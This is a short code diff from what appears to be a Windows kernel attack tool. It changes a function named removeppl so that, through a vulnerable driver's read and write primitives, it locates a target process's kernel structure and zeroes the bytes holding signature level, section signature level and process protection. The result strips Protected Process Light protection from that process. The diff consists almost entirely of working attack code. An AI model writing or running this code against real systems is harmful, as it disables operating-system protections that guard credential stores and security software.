@@ -135,13 +135,16 @@ UINT64 getntoskrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
 void removeppl(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
     UINT64 target = getprocessbypid(driver, pid, offsets);
     
-    UINT64 protection;
-    driver.Read(&protection, target + offsets.EP_PS_PROTECTION, 0x8);
+
     UINT64 siglvl;
     driver.Read(&siglvl, target + offsets.EP_SignatureLevel, 0x8);
-    UINT64 secsiglvl;
-    driver.Read(&secsiglvl, target + offsets.EP_SectionSignatureLevel, 0x8);
 
-    printf("protection: %llx, signature level: %llx, sectionsigleve: %llx \n", protection, siglvl, secsiglvl);
+    printf("overwriting signature level, section signature, and ps_protection here: %016llx\n", siglvl);
+
+    siglvl &= ~0xFFFFFFULL;
+    printf("signature new val: %016llx\n", siglvl);
+
+    driver.Write(target + offsets.EP_SignatureLevel, siglvl);
+    printf("done\n");
 
 }
